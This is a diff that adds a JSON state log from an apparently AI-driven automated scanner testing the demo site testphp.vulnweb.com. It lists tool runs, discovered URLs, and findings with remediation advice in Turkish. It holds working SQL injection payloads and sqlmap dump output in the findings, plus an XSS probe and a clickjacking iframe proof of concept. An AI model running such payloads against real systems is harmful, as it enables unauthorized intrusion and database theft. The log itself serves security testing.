@@ -1,0 +1,398 @@
+{
+  "session_id": "testphp.vulnweb.com_20260305_052428",
+  "target": "http://testphp.vulnweb.com",
+  "started_at": "2026-03-05T05:24:31.505731",
+  "last_updated": "2026-03-05T05:51:37.614599",
+  "iteration": 25,
+  "max_iterations": 50,
+  "status": "running",
+  "technologies": [
+    "ActiveX D27CDB6E-AE6D-11cf-96B8-444553540000",
+    "Email wvs@acunetix.com",
+    "HTTPServer nginx/1.19.0",
+    "nginx 1.19.0",
+    "Object http://download.macromedia.com/pub/shockwave/cabs/flash/swflash.cab#version=6,0,29,0",
+    "PHP 5.6.40-38+ubuntu20.04.1+deb.sury.org+1",
+    "Script text/JavaScript",
+    "X-Powered-By PHP/5.6.40-38+ubuntu20.04.1+deb.sury.org+1"
+  ],
+  "open_ports": [
+    80
+  ],
+  "services": {
+    "80": "http nginx 1.19.0"
+  },
+  "urls_discovered": [
+    "http://testphp.vulnweb.com",
+    "http://testphp.vulnweb.com/admin/",
+    "http://testphp.vulnweb.com/CVS/",
+    "http://testphp.vulnweb.com/images/",
+    "http://testphp.vulnweb.com/pictures/",
+    "http://testphp.vulnweb.com/secured/",
+    "http://testphp.vulnweb.com/vendor/",
+    "http://testphp.vulnweb.com/404.php",
+    "http://testphp.vulnweb.com/admin",
+    "http://testphp.vulnweb.com/artists.php",
+    "http://testphp.vulnweb.com/cart.php",
+    "http://testphp.vulnweb.com/categories.php",
+    "http://testphp.vulnweb.com/cgi-bin",
+    "http://testphp.vulnweb.com/cgi-bin.html",
+    "http://testphp.vulnweb.com/cgi-bin/.html",
+    "http://testphp.vulnweb.com/crossdomain.xml",
+    "http://testphp.vulnweb.com/CVS",
+    "http://testphp.vulnweb.com/CVS/Entries",
+    "http://testphp.vulnweb.com/CVS/Repository",
+    "http://testphp.vulnweb.com/CVS/Root",
+    "http://testphp.vulnweb.com/disclaimer.php",
+    "http://testphp.vulnweb.com/favicon.ico",
+    "http://testphp.vulnweb.com/guestbook.php",
+    "http://testphp.vulnweb.com/images",
+    "http://testphp.vulnweb.com/index.php",
+    "http://testphp.vulnweb.com/index.bak",
+    "http://testphp.vulnweb.com/login.php",
+    "http://testphp.vulnweb.com/logout.php",
+    "http://testphp.vulnweb.com/pictures",
+    "http://testphp.vulnweb.com/product.php",
+    "http://testphp.vulnweb.com/redir.php",
+    "http://testphp.vulnweb.com/search.php",
+    "http://testphp.vulnweb.com/secured",
+    "http://testphp.vulnweb.com/signup.php",
+    "http://testphp.vulnweb.com/userinfo.php",
+    "http://testphp.vulnweb.com/vendor",
+    "http://testphp.vulnweb.com/search.php?test=query",
+    "http://testphp.vulnweb.com/AJAX/index.php",
+    "http://testphp.vulnweb.com/privacy.php",
+    "http://testphp.vulnweb.com/search.php?test="
+  ],
+  "parameters_found": [
+    "http://testphp.vulnweb.com/search.php?test=query",
+    "POST http://testphp.vulnweb.com/search.php?test=query -> searchFor",
+    "POST http://testphp.vulnweb.com/search.php?test=query -> goButton",
+    "http://testphp.vulnweb.com/search.php?test="
+  ],
+  "forms_found": [
+    "POST http://testphp.vulnweb.com/search.php?test=query"
+  ],
+  "findings": [
+    {
+      "id": "F001",
+      "severity": "medium",
+      "category": "info",
+      "title": "Outdated PHP (5.6.40)",
+      "description": "PHP 5.6.40 is EOL",
+      "evidence": "X-Powered-By: PHP/5.6.40",
+      "url": "http://testphp.vulnweb.com",
+      "tool_used": "whatweb",
+      "exploitable": false,
+      "verified": true,
+      "cvss_score": 5.3,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+      "cwe_id": "CWE-200",
+      "cwe_name": "Exposure of Sensitive Information",
+      "owasp_category": "Security Misconfiguration",
+      "owasp_id": "A05:2021",
+      "remediation": "1) Hata mesajlarında teknik detay göstermeyin\n2) Server header'ını gizleyin\n3) Version bilgisini kaldırın\n4) Debug mode'u production'da kapatın",
+      "pci_dss": "6.5.5",
+      "iso27001": "A.14.1.2",
+      "nist": "SI-11"
+    },
+    {
+      "id": "F002",
+      "severity": "critical",
+      "category": "sqli",
+      "title": "SQLi in 'param' - search.php",
+      "description": "Types: confirmed",
+      "evidence": "Type: boolean-based blind\nPayload: test=query' AND 4286=(SELECT (CASE WHEN (4286=4286) THEN 4286 ELSE (SELECT 7172 UNION SELECT 9793) END))-- -\nType: error-based\nPayload: test=query' AND EXTRACTVALUE(1625,CONCAT(0x5c,0x717a717071,(SELECT (ELT(1625=1625,1))),0x7171707171))-- OUmP\nType: time-based blind\nPayload: test=query' AND (SELECT 3527 FROM (SELECT(SLEEP(5)))xpQG)-- bIMc\nType: UNION query\nPayload: test=query' UNION ALL SELECT NULL,CONCAT(0x717a717071,0x56636c766d4d53696b6d565a4d554f4b63725156",
+      "url": "http://testphp.vulnweb.com/search.php?test=query",
+      "tool_used": "sqlmap_url",
+      "exploitable": true,
+      "verified": true,
+      "cvss_score": 9.8,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "cwe_id": "CWE-89",
+      "cwe_name": "SQL Injection",
+      "owasp_category": "Injection",
+      "owasp_id": "A03:2021",
+      "remediation": "1) Parametrized queries/prepared statements kullanın\n2) ORM (SQLAlchemy, Hibernate) kullanın\n3) Input validation ve whitelist filtering uygulayın\n4) DB kullanıcı yetkilerini minimum seviyeye indirin\n5) WAF kuralları ekleyin",
+      "pci_dss": "6.5.1",
+      "iso27001": "A.14.2.5",
+      "nist": "SI-10"
+    },
+    {
+      "id": "F003",
+      "severity": "critical",
+      "category": "sqli",
+      "title": "DB Dump - 4 databases",
+      "description": "DBs: starting, acuart, information_schema, ending",
+      "evidence": "        ___\n       __H__\n ___ ___[,]_____ ___ ___  {1.10.2#stable}\n|_ -| . [,]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n      |_|V...       |_|   https://sqlmap.org\n\n[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program\n\n[*] starting @ 21:39:26 /2026-03-04/\n\n[2",
+      "url": "http://testphp.vulnweb.com/search.php?test=query",
+      "tool_used": "sqlmap_dump",
+      "exploitable": true,
+      "verified": true,
+      "cvss_score": 9.8,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+      "cwe_id": "CWE-89",
+      "cwe_name": "SQL Injection",
+      "owasp_category": "Injection",
+      "owasp_id": "A03:2021",
+      "remediation": "1) Parametrized queries/prepared statements kullanın\n2) ORM (SQLAlchemy, Hibernate) kullanın\n3) Input validation ve whitelist filtering uygulayın\n4) DB kullanıcı yetkilerini minimum seviyeye indirin\n5) WAF kuralları ekleyin",
+      "pci_dss": "6.5.1",
+      "iso27001": "A.14.2.5",
+      "nist": "SI-10"
+    },
+    {
+      "id": "F004",
+      "severity": "medium",
+      "category": "csrf",
+      "title": "Missing CSRF Protection",
+      "description": "Forms found without anti-CSRF tokens",
+      "evidence": "[!] POST request accepted without CSRF token (might be vulnerable)\n[VERIFIED] Forms found: 1, Vulnerable: 1",
+      "url": "http://testphp.vulnweb.com/search.php",
+      "tool_used": "csrf_test",
+      "exploitable": false,
+      "verified": true,
+      "cvss_score": 6.5,
+      "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:H/A:N",
+      "cwe_id": "CWE-352",
+      "cwe_name": "Cross-Site Request Forgery",
+      "owasp_category": "Broken Access Control",
+      "owasp_id": "A01:2021",
+      "remediation": "1) Anti-CSRF token kullanın (synchronizer token pattern)\n2) SameSite cookie attribute kullanın\n3) Origin/Referer header doğrulayın\n4) Double submit cookie pattern uygulayın",
+      "pci_dss": "6.5.9",
+      "iso27001": "A.14.2.5",
+      "nist": "SI-10"
+    }
+  ],
+  "actions_taken": [
+    {
+      "iteration": 1,
+      "tool": "nmap_scan",
+      "args": "{\"target\": \"http://testphp.vulnweb.com\", \"args\": \"-sV -sC -T4\"}",
+      "success": true,
+      "summary": "Host is up (0.25s latency).\nNot shown: 999 filtered tcp ports (no-response)\nPORT   STATE SERVICE VERSION\n80/tcp open  http    nginx 1.19.0\n|_http-title: Home of Acunetix Art\nService detection performe",
+      "exec_time": 39.20847845077515
+    },
+    {
+      "iteration": 2,
+      "tool": "nikto_scan",
+      "args": "{\"target\": \"http://testphp.vulnweb.com\"}",
+      "success": true,
+      "summary": "+ /: Retrieved x-powered-by header: PHP/5.6.40-38+ubuntu20.04.1+deb.sury.org+1.\n+ /: The anti-clickjacking X-Frame-Options header is not present. See: https://developer.mozilla.org/en-US/docs/Web/HTTP",
+      "exec_time": 99.88329768180847
+    },
+    {
+      "iteration": 3,
+      "tool": "nuclei_scan",
+      "args": "{\"target\": \"http://testphp.vulnweb.com\", \"severity\": \"critical,high,medium\"}",
+      "success": true,
+      "summary": "No vulnerabilities found by nuclei",
+      "exec_time": 259.0892391204834
+    },
+    {
+      "iteration": 4,
+      "tool": "whatweb",
+      "args": "{\"target\": \"http://testphp.vulnweb.com\"}",
+      "success": true,
+      "summary": "WhatWeb report for http://testphp.vulnweb.com\nStatus    : 200 OK\nTitle     : Home of Acunetix Art\nIP        : 44.228.249.3\nCountry   : UNITED STATES, US\nSummary   : ActiveX[D27CDB6E-AE6D-11cf-96B8-444",
+      "exec_time": 24.46071767807007
+    },
+    {
+      "iteration": 5,
+      "tool": "gobuster_dir",
+      "args": "{\"target\": \"http://testphp.vulnweb.com\", \"wordlist\": \"/usr/share/wordlists/dirb/common.txt\", \"extensions\": \"php,html,txt,bak\"}",
+      "success": true,
+      "summary": "admin                (Status: 301) [Size: 169] [--> http://testphp.vulnweb.com/admin/]\nartists.php          (Status: 200) [Size: 5328]\ncart.php             (Status: 200) [Size: 4903]\ncategories.php   ",
+      "exec_time": 196.28291535377502
+    },
+    {
+      "iteration": 6,
+      "tool": "fetch_page",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/admin/\"}",
+      "success": true,
+      "summary": "Page elements (2):\n<a href=\"../\">\n<a href=\"create.sql\">",
+      "exec_time": 5.6544694900512695
+    },
+    {
+      "iteration": 7,
+      "tool": "fetch_page",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/create.sql\"}",
+      "success": true,
+      "summary": "404 Not Found 404 Not Found nginx/1.19.0",
+      "exec_time": 5.655734300613403
+    },
+    {
+      "iteration": 8,
+      "tool": "fetch_page",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/\"}",
+      "success": true,
+      "summary": "Page elements (31):\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=iso-8859-2\">\n<link rel=\"stylesheet\" href=\"style.css\" type=\"text/css\">\n<script language=\"JavaScript\" type=\"text/JavaScrip",
+      "exec_time": 5.66817045211792
+    },
+    {
+      "iteration": 9,
+      "tool": "sqlmap_url",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php?test=query\"}",
+      "success": true,
+      "summary": "[21:38:39] [INFO] resuming back-end DBMS 'mysql'\nParameter: test (GET)\nType: boolean-based blind\nTitle: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)\nPayload: test=query' AND 4",
+      "exec_time": 7.90424656867981
+    },
+    {
+      "iteration": 10,
+      "tool": "sqlmap_dump",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php?test=query\"}",
+      "success": true,
+      "summary": "___ ___[,]_____ ___ ___  {1.10.2#stable}\n|_ -| . [,]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n|_|V...       |_|   https://sqlmap.org\n[21:39:32] [INFO] fetching database names\navailable databases [2]:",
+      "exec_time": 7.228895902633667
+    },
+    {
+      "iteration": 11,
+      "tool": "xss_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\", \"payload\": \"<script>alert(1)</script>\"}",
+      "success": true,
+      "summary": "[*] XSS not confirmed after 14 payloads.\nURL: http://testphp.vulnweb.com/search.php?test=",
+      "exec_time": 96.94971323013306
+    },
+    {
+      "iteration": 14,
+      "tool": "csrf_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"searchFor\"}",
+      "success": true,
+      "summary": "[!] POST request accepted without CSRF token (might be vulnerable)",
+      "exec_time": 11.47342324256897
+    },
+    {
+      "iteration": 15,
+      "tool": "cors_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\"}",
+      "success": true,
+      "summary": "[*] CORS properly configured - no misconfiguration found.",
+      "exec_time": 22.978325128555298
+    },
+    {
+      "iteration": 16,
+      "tool": "clickjacking_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\"}",
+      "success": true,
+      "summary": "[!!!] CLICKJACKING VULNERABLE - No X-Frame-Options or CSP frame-ancestors!\n[*] PoC: <iframe src='http://testphp.vulnweb.com/search.php' width='100%' height='500'></iframe>",
+      "exec_time": 5.657069683074951
+    },
+    {
+      "iteration": 17,
+      "tool": "sqlmap_post",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"data\": \"test=&searchFor=query\"}",
+      "success": true,
+      "summary": "___\n__H__\n___ ___[.]_____ ___ ___  {1.10.2#stable}\n|_ -| . [\"]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n|_|V...       |_|   https://sqlmap.org\n[!] legal disclaimer: Usage of sqlmap for attacking target",
+      "exec_time": 7.1844189167022705
+    },
+    {
+      "iteration": 18,
+      "tool": "open_redirect_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\"}",
+      "success": true,
+      "summary": "[*] No open redirect found on http://testphp.vulnweb.com/search.php param=test",
+      "exec_time": 45.71087956428528
+    },
+    {
+      "iteration": 19,
+      "tool": "sqlmap_post",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"data\": \"searchFor=query\"}",
+      "success": true,
+      "summary": "___\n__H__\n___ ___[']_____ ___ ___  {1.10.2#stable}\n|_ -| . [\"]     | .'| . |\n|___|_  [.]_|_|_|__,|  _|\n|_|V...       |_|   https://sqlmap.org\n[!] legal disclaimer: Usage of sqlmap for attacking target",
+      "exec_time": 7.23490309715271
+    },
+    {
+      "iteration": 20,
+      "tool": "sqlmap_post",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php?test=query\", \"data\": \"goButton=submit\"}",
+      "success": true,
+      "summary": "___\n__H__\n___ ___[\"]_____ ___ ___  {1.10.2#stable}\n|_ -| . [\"]     | .'| . |\n|___|_  [']_|_|_|__,|  _|\n|_|V...       |_|   https://sqlmap.org\n[!] legal disclaimer: Usage of sqlmap for attacking target",
+      "exec_time": 7.164328336715698
+    },
+    {
+      "iteration": 22,
+      "tool": "crlf_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\"}",
+      "success": true,
+      "summary": "[*] CRLF injection not detected.",
+      "exec_time": 11.388345956802368
+    },
+    {
+      "iteration": 23,
+      "tool": "idor_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\"}",
+      "success": true,
+      "summary": "[*] Responses appear uniform - IDOR less likely.\nID=1: 200:4732\nID=2: 200:4732\nID=100: 200:4732\nID=999: 200:4732\nID=0: 200:4732\nID=-1: 200:4732",
+      "exec_time": 34.1654589176178
+    },
+    {
+      "iteration": 24,
+      "tool": "sqlmap_post",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"data\": \"searchFor=1\"}",
+      "success": true,
+      "summary": "___\n__H__\n___ ___[)]_____ ___ ___  {1.10.2#stable}\n|_ -| . [.]     | .'| . |\n|___|_  [\"]_|_|_|__,|  _|\n|_|V...       |_|   https://sqlmap.org\n[!] legal disclaimer: Usage of sqlmap for attacking target",
+      "exec_time": 7.1875715255737305
+    },
+    {
+      "iteration": 25,
+      "tool": "lfi_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\"}",
+      "success": true,
+      "summary": "[*] LFI not confirmed after 9 payloads.\nTarget: http://testphp.vulnweb.com/search.php?test=",
+      "exec_time": 51.333579540252686
+    }
+  ],
+  "failed_actions": [
+    {
+      "iteration": 12,
+      "tool": "xss_test",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"param\": \"test\", \"payload\": \"<script>alert(1)</scri",
+      "success": false,
+      "summary": "BLOCKED: duplicate"
+    },
+    {
+      "iteration": 13,
+      "tool": "sqlmap_url",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php?test=\"}",
+      "success": false,
+      "summary": "BLOCKED: duplicate"
+    },
+    {
+      "iteration": 21,
+      "tool": "sqlmap_post",
+      "args": "{\"url\": \"http://testphp.vulnweb.com/search.php\", \"data\": \"searchFor=query\"}",
+      "success": false,
+      "summary": "BLOCKED: duplicate"
+    }
+  ],
+  "notes": [],
+  "action_hashes": [
+    "nikto_scan::{\"target\": \"http://testphp.vulnweb.com\"}",
+    "xss_test::{\"param\": \"test\", \"payload\": \"<script>alert(1)</script>\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "clickjacking_test::{\"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "fetch_page::{\"url\": \"http://testphp.vulnweb.com/admin/\"}",
+    "cors_test::{\"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "csrf_test::{\"param\": \"searchfor\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "sqlmap_post::{\"data\": \"test=&searchfor=query\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "sqlmap_post::{\"data\": \"searchfor=1\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "sqlmap_post::{\"data\": \"gobutton=submit\", \"url\": \"http://testphp.vulnweb.com/search.php?test=*\"}",
+    "sqlmap_dump::{\"url\": \"http://testphp.vulnweb.com/search.php?test=*\"}",
+    "nmap_scan::{\"args\": \"-sv -sc -t4\", \"target\": \"http://testphp.vulnweb.com\"}",
+    "crlf_test::{\"param\": \"test\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "idor_test::{\"param\": \"test\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "open_redirect_test::{\"param\": \"test\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "nuclei_scan::{\"severity\": \"critical,high,medium\", \"target\": \"http://testphp.vulnweb.com\"}",
+    "fetch_page::{\"url\": \"http://testphp.vulnweb.com/\"}",
+    "whatweb::{\"target\": \"http://testphp.vulnweb.com\"}",
+    "fetch_page::{\"url\": \"http://testphp.vulnweb.com/create.sql\"}",
+    "sqlmap_url::{\"url\": \"http://testphp.vulnweb.com/search.php?test=*\"}",
+    "gobuster_dir::{\"extensions\": \"php,html,txt,bak\", \"target\": \"http://testphp.vulnweb.com\", \"wordlist\": \"/usr/share/wordlists/dirb/common.txt\"}",
+    "lfi_test::{\"param\": \"test\", \"url\": \"http://testphp.vulnweb.com/search.php\"}",
+    "sqlmap_post::{\"data\": \"searchfor=query\", \"url\": \"http://testphp.vulnweb.com/search.php\"}"
+  ],
+  "waf_detected": false,
+  "waf_name": "",
+  "waf_evasion_mode": "normal",
+  "total_tokens_used": 89947,
+  "ai_calls": 25,
+  "elapsed_seconds": 1626.1088564395905
+}
